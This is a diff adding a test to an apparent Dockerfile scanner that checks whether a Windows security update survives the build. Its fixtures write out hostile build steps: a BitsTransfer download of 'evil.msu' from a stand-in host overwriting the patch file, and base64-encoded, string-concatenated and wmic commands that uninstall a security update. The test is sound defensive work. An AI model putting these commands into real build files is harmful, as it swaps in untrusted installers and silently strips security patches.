@@ -570,3 +570,58 @@ test("ENV/ARG precedence, EncodedCommand and expand traps exit 1", () => {
     assert.equal(JSON.parse(r.stdout).overall, "PATCHED", name);
   }
 });
+
+test("BitsTransfer, ren, iex base64, concat verb and wmic traps exit 1", () => {
+  const fixed =
+    "FROM mcr.microsoft.com/dotnet/framework/aspnet:4.8.1-windowsservercore-ltsc2022-20261208\n";
+  const sc =
+    "FROM mcr.microsoft.com/windows/servercore/iis:windowsservercore-ltsc2022\n";
+  const bound = "COPY KB5137287.msu C:\\app\\update.msu\n";
+  const install = "RUN wusa.exe C:\\app\\update.msu /quiet\n";
+  const enc = (s) => Buffer.from(s, "utf16le").toString("base64");
+  const uninstall = enc("wusa.exe /uninstall /kb:5137284 /quiet");
+  const cases = {
+    "bits positional overwrite":
+      sc +
+      bound +
+      'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu C:\\app\\update.msu"\n' +
+      install,
+    "bits directory destination":
+      sc +
+      bound +
+      'RUN powershell -Command "Start-BitsTransfer -Source https://example.invalid/update.msu -Destination C:\\app\\"\n' +
+      install,
+    "ren bound file":
+      sc + bound + "RUN ren C:\\app\\update.msu old.msu\n" + install,
+    "iex base64 uninstall of fixed tag":
+      fixed +
+      `RUN powershell -Command "iex ([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('${uninstall}')))"\n`,
+    "concatenated verb uninstall of fixed tag":
+      fixed +
+      "RUN powershell -Command \"& ('wu'+'sa.exe') /uninstall /kb:5137284\"\n",
+    "wmic qfe uninstall of fixed tag":
+      fixed + "RUN wmic qfe where HotFixID=KB5137284 call uninstall\n",
+  };
+  for (const [name, dockerfile] of Object.entries(cases)) {
+    const dir = tempTree({ Dockerfile: dockerfile });
+    const r = run(["scan", dir, "--json"]);
+    assert.equal(r.code, 1, name);
+    assert.equal(JSON.parse(r.stdout).overall, "AT-RISK", name);
+  }
+  const controls = {
+    "bits elsewhere":
+      sc +
+      bound +
+      'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu C:\\other\\evil.msu"\n' +
+      install,
+    "ren elsewhere": sc + bound + "RUN ren C:\\other\\x.msu y.msu\n" + install,
+    "wmic other KB":
+      fixed + "RUN wmic qfe where HotFixID=KB5137287 call uninstall\n",
+  };
+  for (const [name, dockerfile] of Object.entries(controls)) {
+    const dir = tempTree({ Dockerfile: dockerfile });
+    const r = run(["scan", dir, "--json"]);
+    assert.equal(r.code, 0, name);
+    assert.equal(JSON.parse(r.stdout).overall, "PATCHED", name);
+  }
+});
